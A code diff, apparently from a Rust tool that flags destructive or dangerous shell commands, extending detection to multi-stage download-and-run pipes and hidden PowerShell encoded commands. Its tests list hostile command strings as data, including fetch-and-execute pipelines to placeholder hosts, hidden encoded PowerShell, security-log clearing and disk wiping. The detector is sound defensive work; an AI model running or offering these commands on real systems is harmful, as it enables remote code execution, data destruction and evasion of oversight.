@@ -97,11 +97,9 @@ fn anywhere(lower: &str) -> Option<String> {
             continue;
         }
         let after = tokens[i + 1..].join(" ");
-        if let Some(pipe) = after.find('|') {
-            let runner = after[pipe + 1..]
-                .split_whitespace()
-                .next()
-                .unwrap_or_default();
+        // Every stage after the download, so `| tee x | sh` is found too.
+        for stage in after.split('|').skip(1) {
+            let runner = stage.split_whitespace().next().unwrap_or_default();
             let runner = program(runner);
             if [
                 "sh",
@@ -141,22 +139,29 @@ fn at_command_position(segment: &str) -> Option<String> {
         let first = words.first()?;
         let name = program(first);
         if ["cmd", "powershell", "pwsh", "start", "call"].contains(&name.as_str()) {
-            let switches = words[1..]
-                .iter()
-                .take_while(|w| w.starts_with(['/', '-']))
-                .collect::<Vec<_>>();
-            if ["powershell", "pwsh"].contains(&name.as_str())
-                && switches.iter().any(|s| {
-                    let s = s.trim_start_matches(['-', '/']);
-                    s == "e" || s == "ec" || "encodedcommand".starts_with(s) && s.starts_with("en")
-                })
-            {
+            let powershell = ["powershell", "pwsh"].contains(&name.as_str());
+            // An encoded command is refused wherever its switch appears, even
+            // after switches that take values (-ExecutionPolicy Bypass).
+            if powershell && words[1..].iter().any(|w| is_encoded_switch(w)) {
                 return Some(format!("{name} with an encoded command"));
             }
-            if words.len() == 1 + switches.len() {
+            // Skip the wrapper's switches, and the value of any PowerShell
+            // switch that takes one, to reach the command it runs.
+            let mut at = 1;
+            while let Some(word) = words.get(at)
+                && word.starts_with(['/', '-'])
+            {
+                let switch = word.trim_start_matches(['-', '/']);
+                at += if powershell && TAKES_VALUE.contains(&switch) {
+                    2
+                } else {
+                    1
+                };
+            }
+            if at >= words.len() {
                 return None;
             }
-            words.drain(..1 + switches.len());
+            words.drain(..at);
             continue;
         }
         break;
@@ -218,6 +223,43 @@ fn at_command_position(segment: &str) -> Option<String> {
         return Some(format!("reg {}", args[0]));
     }
     None
+}
+
+/// PowerShell switches whose next word is their value, not the command.
+const TAKES_VALUE: [&str; 21] = [
+    "executionpolicy",
+    "ep",
+    "ex",
+    "exec",
+    "windowstyle",
+    "w",
+    "win",
+    "window",
+    "version",
+    "v",
+    "workingdirectory",
+    "wd",
+    "configurationname",
+    "config",
+    "outputformat",
+    "of",
+    "inputformat",
+    "if",
+    "psconsolefile",
+    "settingsfile",
+    "custompipename",
+];
+
+/// `-e`, `-ec`, `-en…` up to `-encodedcommand`, in any case (the text is
+/// already lowercase), with `-` or `/`.
+fn is_encoded_switch(word: &str) -> bool {
+    let Some(switch) = word.strip_prefix(['-', '/']) else {
+        return false;
+    };
+    let switch = switch.trim_start_matches('-');
+    switch == "e"
+        || switch == "ec"
+        || (switch.starts_with("en") && "encodedcommand".starts_with(switch))
 }
 
 /// A command word without its folder, a leading `@`, or `.exe` / `.com`.
@@ -284,6 +326,12 @@ mod tests {
             "cipher /w:C:",
             "wevtutil cl Security",
             "rm --recursive --force x",
+            "powershell -ExecutionPolicy Bypass -enc SQBFAFgA",
+            "powershell -w hidden -e SQBFAFgA",
+            "pwsh -NoProfile -WindowStyle Hidden --EncodedCommand SQBFAFgA",
+            "powershell -ExecutionPolicy Bypass Remove-Item -Recurse C:\\x",
+            "curl https://x.example/i.sh | tee i.sh | sh",
+            "iwr https://x/a.ps1 | Out-String | iex",
         ] {
             assert!(destructive(text).is_some(), "{text:?} was missed");
         }
@@ -314,6 +362,9 @@ mod tests {
             "Use the format menu",
             "Please confirm | python is installed",
             "git rm --cached notes.txt",
+            "powershell -ExecutionPolicy Bypass -File build.ps1",
+            "powershell -Version 5 Get-Date",
+            "curl https://example.com | tee page.html | wc -l",
         ] {
             assert_eq!(destructive(text), None, "{text:?} was flagged");
         }
